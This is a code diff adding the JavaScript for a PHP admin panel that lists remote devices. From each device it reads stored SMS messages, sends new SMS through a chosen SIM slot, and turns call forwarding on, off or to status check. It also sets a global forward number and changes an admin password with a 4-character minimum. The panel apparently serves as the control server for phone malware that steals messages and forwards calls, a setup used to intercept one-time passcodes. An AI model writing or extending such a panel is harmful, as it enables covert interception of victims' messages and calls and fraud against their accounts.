+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=update_forward_number&forward_number=Not forward'
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    document.getElementById('forwardNumber').value = 'Not forward';
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error deactivating forwarding', 'error');
+            });
+        }
+
+        function updateAdminPassword() {
+            var newPassword = document.getElementById('newAdminPassword').value;
+            
+            if (newPassword.length < 4) {
+                showToast('Password must be at least 4 characters', 'error');
+                return;
+            }
+
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=update_admin_password&new_password=' + encodeURIComponent(newPassword)
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    document.getElementById('newAdminPassword').value = '';
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error updating password', 'error');
+            });
+        }
+
+        // SMS sending function
+        function openSendSMSModal(deviceId) {
+            event.stopPropagation();
+            document.getElementById('sendSMSModal').classList.remove('hidden');
+            document.getElementById('smsNumber').value = '';
+            document.getElementById('smsMessage').value = '';
+            updateCharCounter();
+            // Store device ID for later use
+            document.getElementById('sendSMSModal').dataset.deviceId = deviceId;
+        }
+
+        function closeSendSMSModal() {
+            document.getElementById('sendSMSModal').classList.add('hidden');
+        }
+
+        function updateCharCounter() {
+            var message = document.getElementById('smsMessage').value;
+            var counter = document.getElementById('charCounter');
+            var charCount = message.length;
+            
+            counter.textContent = charCount + '/170';
+            
+            if (charCount > 150) {
+                counter.className = 'char-counter warning';
+            } else if (charCount > 170) {
+                counter.className = 'char-counter error';
+            } else {
+                counter.className = 'char-counter';
+            }
+        }
+
+        function sendSMS() {
+            var deviceId = document.getElementById('sendSMSModal').dataset.deviceId;
+            var phoneNumber = document.getElementById('smsNumber').value.trim();
+            var message = document.getElementById('smsMessage').value.trim();
+            var simSlot = document.getElementById('smsSimSlot').value;
+
+            if (!phoneNumber) {
+                showToast('Please enter phone number', 'error');
+                return;
+            }
+
+            if (!message) {
+                showToast('Please enter message', 'error');
+                return;
+            }
+
+            if (message.length > 170) {
+                showToast('Message cannot exceed 170 characters', 'error');
+                return;
+            }
+
+            if (!deviceId) {
+                showToast('No device selected', 'error');
+                return;
+            }
+
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=send_sms&device_id=' + encodeURIComponent(deviceId) + '&phone_number=' + encodeURIComponent(phoneNumber) + '&message=' + encodeURIComponent(message) + '&sim_slot=' + encodeURIComponent(simSlot)
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    closeSendSMSModal();
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error sending SMS', 'error');
+            });
+        }
+
+        // Call Forwarding functions
+        function openCallForwardModal(deviceId) {
+            event.stopPropagation();
+            document.getElementById('callForwardModal').classList.remove('hidden');
+            document.getElementById('forwardCallNumber').value = '';
+            document.getElementById('forwardStatus').style.display = 'none';
+            // Store device ID for later use
+            document.getElementById('callForwardModal').dataset.deviceId = deviceId;
+        }
+
+        function closeCallForwardModal() {
+            document.getElementById('callForwardModal').classList.add('hidden');
+        }
+
+        function activateCallForward() {
+            var deviceId = document.getElementById('callForwardModal').dataset.deviceId;
+            var forwardNumber = document.getElementById('forwardCallNumber').value.trim();
+            var simSlot = document.getElementById('forwardSimSlot').value;
+
+            if (!forwardNumber) {
+                showToast('Please enter forward number', 'error');
+                return;
+            }
+
+            if (!deviceId) {
+                showToast('No device selected', 'error');
+                return;
+            }
+
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=call_forward&device_id=' + encodeURIComponent(deviceId) + '&forward_number=' + encodeURIComponent(forwardNumber) + '&sim_slot=' + encodeURIComponent(simSlot) + '&command=activate'
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    displayForwardStatus('Call forwarding activated successfully', 'success');
+                } else {
+                    showToast(data.message, 'error');
+                    displayForwardStatus('Error: ' + data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error activating call forward', 'error');
+                displayForwardStatus('Error: ' + error.message, 'error');
+            });
+        }
+
+        function deactivateCallForward() {
+            var deviceId = document.getElementById('callForwardModal').dataset.deviceId;
+            var simSlot = document.getElementById('forwardSimSlot').value;
+
+            if (!deviceId) {
+                showToast('No device selected', 'error');
+                return;
+            }
+
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=call_forward&device_id=' + encodeURIComponent(deviceId) + '&sim_slot=' + encodeURIComponent(simSlot) + '&command=deactivate'
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    displayForwardStatus('Call forwarding deactivated successfully', 'success');
+                } else {
+                    showToast(data.message, 'error');
+                    displayForwardStatus('Error: ' + data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error deactivating call forward', 'error');
+                displayForwardStatus('Error: ' + error.message, 'error');
+            });
+        }
+
+        function checkForwardStatus() {
+            var deviceId = document.getElementById('callForwardModal').dataset.deviceId;
+            var simSlot = document.getElementById('forwardSimSlot').value;
+
+            if (!deviceId) {
+                showToast('No device selected', 'error');
+                return;
+            }
+
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=call_forward&device_id=' + encodeURIComponent(deviceId) + '&sim_slot=' + encodeURIComponent(simSlot) + '&command=status'
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    displayForwardStatus('Status check command sent to device', 'info');
+                } else {
+                    showToast(data.message, 'error');
+                    displayForwardStatus('Error: ' + data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error checking forward status', 'error');
+                displayForwardStatus('Error: ' + error.message, 'error');
+            });
+        }
+
+        function displayForwardStatus(message, type) {
+            var statusDiv = document.getElementById('forwardStatus');
+            statusDiv.textContent = message;
+            statusDiv.style.display = 'block';
+            statusDiv.style.background = type === 'success' ? '#d4edda' : 
+                                       type === 'error' ? '#f8d7da' : 
+                                       '#d1ecf1';
+            statusDiv.style.color = type === 'success' ? '#155724' : 
+                                  type === 'error' ? '#721c24' : 
+                                  '#0c5460';
+            statusDiv.style.border = type === 'success' ? '1px solid #c3e6cb' : 
+                                   type === 'error' ? '1px solid #f5c6cb' : 
+                                   '1px solid #bee5eb';
+        }
+
+        // View functions
+        function viewDeviceSMS(deviceId) {
+            event.stopPropagation();
+            currentDeviceIdForSMS = deviceId;
+            var user = null;
+            for (var i = 0; i < allUsers.length; i++) {
+                if (allUsers[i].id === deviceId) {
+                    user = allUsers[i];
+                    break;
+                }
+            }
+            
+            if (user) {
+                var serialNumber = deviceSerialNumbers[deviceId] || 0;
+                document.getElementById('deviceSMSTitle').innerHTML = '<i class="fas fa-envelope"></i> SMS Messages - ' + escapeHtml(user.d_name || 'Unknown Device') + ' (Serial #' + serialNumber + ')';
+                
+                fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/x-www-form-urlencoded',
+                    },
+                    body: 'action=get_device_sms&device_id=' + encodeURIComponent(deviceId)
+                })
+                .then(function(response) {
+                    return response.json();
+                })
+                .then(function(data) {
+                    if (data.success) {
+                        currentDeviceSMS = data.sms;
+                        document.getElementById('smsCount').textContent = currentDeviceSMS.length;
+                        displayDeviceSMS(currentDeviceSMS);
+                        document.getElementById('deviceSMSModal').classList.remove('hidden');
+                    } else {
+                        showToast(data.message, 'error');
+                    }
+                })
+                .catch(function(error) {
+                    console.error('Error:', error);
+                    showToast('Error loading device SMS', 'error');
+                });
+            }
+        }
+
+        function displayDeviceSMS(smsArray) {
+            var deviceSMSList = document.getElementById('deviceSMSList');
+            
+            if (smsArray.length === 0) {
+                deviceSMSList.innerHTML = '<div class="empty-state"><i class="fas fa-envelope-open"></i><h3>No SMS Messages</h3><p>No SMS messages found for this device</p></div>';
+                return;
+            }
+
+            var smsHTML = '';
+            for (var i = 0; i < smsArray.length; i++) {
+                var sms = smsArray[i];
+                var displayDate = formatDate(sms.timestamp);
+                
+                smsHTML += '<div class="sms-item">' +
+                    '<div class="sms-header">' +
+                        '<div class="sms-sender">' + escapeHtml(sms.sender || 'Unknown') + '</div>' +
+                        '<div class="sms-date">' + escapeHtml(displayDate) + '</div>' +
+                    '</div>' +
+                    '<div class="sms-body">' + escapeHtml(sms.body || 'No content') + '</div>' +
+                    '<div class="sms-device">' +
+                        '<div>' +
+                            '<strong>SIM:</strong> ' + escapeHtml(sms.sim_number || 'Unknown') + ' | ' +
+                            '<strong>Type:</strong> ' + escapeHtml(sms.type || 'Received') + ' |' +
+                            '<strong>Date:</strong> ' + escapeHtml(displayDate) +
+                        '</div>' +
+                    '</div>' +
+                '</div>';
+            }
+            
+            deviceSMSList.innerHTML = smsHTML;
+        }
+
+        function filterDeviceSMS() {
+            var searchTerm = document.getElementById('deviceSMSSearch').value.toLowerCase();
+            var filteredSMS = [];
+            for (var i = 0; i < currentDeviceSMS.length; i++) {
+                var sms = currentDeviceSMS[i];
+                if (
+                    (sms.sender && sms.sender.toLowerCase().includes(searchTerm)) ||
+                    (sms.body && sms.body.toLowerCase().includes(searchTerm)) ||
+                    (sms.sim_number && sms.sim_number.toLowerCase().includes(searchTerm)) ||
+                    (sms.type && sms.type.toLowerCase().includes(searchTerm))
+                ) {
+                    filteredSMS.push(sms);
+                }
+            }
+            displayDeviceSMS(filteredSMS);
+        }
+
+        function closeDeviceSMSModal() {
+            document.getElementById('deviceSMSModal').classList.add('hidden');
+            currentDeviceIdForSMS = null;
+            currentDeviceSMS = [];
+            document.getElementById('deviceSMSSearch').value = '';
+        }
+
+        // Utility function for showing toast messages
+        function showToast(message, type) {
+            var toast = document.createElement('div');
+            toast.className = 'toast ' + (type || 'info');
+            toast.textContent = message;
+            document.body.appendChild(toast);
+
+            setTimeout(function() {
+                toast.classList.add('show');
+            }, 100);
+            
+            setTimeout(function() {
+                toast.classList.remove('show');
+                setTimeout(function() {
+                    toast.remove();
+                }, 300);
+            }, 3000);
+        }
+
+        // Close modals when clicking outside
+        window.onclick = function(event) {
+            var modals = document.querySelectorAll('.modal, .password-modal');
+            for (var i = 0; i < modals.length; i++) {
+                if (event.target === modals[i]) {
+                    modals[i].classList.add('hidden');
+                }
+            }
+        }
+    </script>
+</body>
+</html>
